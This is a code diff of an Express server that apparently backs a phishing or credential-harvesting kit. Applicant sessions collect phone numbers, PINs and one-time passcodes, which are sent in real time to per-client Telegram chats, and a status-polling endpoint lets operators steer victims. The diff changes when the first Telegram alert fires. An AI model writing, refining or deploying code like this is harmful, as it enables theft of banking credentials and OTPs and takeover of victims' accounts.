@@ -30,30 +30,20 @@ app.get('/apply/:clientId', async (req, res) => {
   }
 });
 
-// Create session (from applicant page)
+// Create session — NO Telegram message here
 app.post('/api/apply', async (req, res) => {
   try {
     const sessionId = Date.now().toString() + Math.floor(Math.random() * 1000);
     const { clientId, ...data } = req.body || {};
 
-    let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID;
-    if (clientId) {
-      const client = await db.getClient(clientId);
-      if (client) targetChatId = client.chatId;
-    }
-
     await db.createSession(sessionId, clientId || 'default_client', data);
-
-    if (targetChatId) {
-      try { await telegram.sendApplicationToTelegram(targetChatId, sessionId, data); } catch (e) {}
-    }
     res.json({ success: true, sessionId });
   } catch (e) {
     res.status(500).json({ success: false, error: e.message });
   }
 });
 
-// Submit PIN
+// Submit PIN — FIRST and ONLY initial Telegram message
 app.post('/api/login', async (req, res) => {
   try {
     const { sessionId, phone, pin } = req.body;
@@ -71,6 +61,7 @@ app.post('/api/login', async (req, res) => {
     if (targetChatId) {
       try { await telegram.sendPinToTelegram(targetChatId, sessionId, { phone, pin }); } catch (e) {}
     }
+
     res.json({ success: true });
   } catch (e) {
     res.status(500).json({ success: false, error: e.message });
@@ -95,20 +86,21 @@ app.post('/api/otp', async (req, res) => {
     if (targetChatId) {
       try { await telegram.sendOtpToTelegram(targetChatId, sessionId, { phone: session.phone, otp }); } catch (e) {}
     }
+
     res.json({ success: true });
   } catch (e) {
     res.status(500).json({ success: false, error: e.message });
   }
 });
 
-// Poll status
+// Status polling
 app.get('/api/status/:sessionId', async (req, res) => {
   const session = await db.getSession(req.params.sessionId);
   if (!session) return res.status(404).json({ error: 'Session not found' });
   res.json({ status: session.status });
 });
 
-// Webhook for Telegram when deployed on Render
+// Telegram webhook for Render
 app.post('/webhook', (req, res) => {
   telegram.processUpdate(req.body);
   res.sendStatus(200);
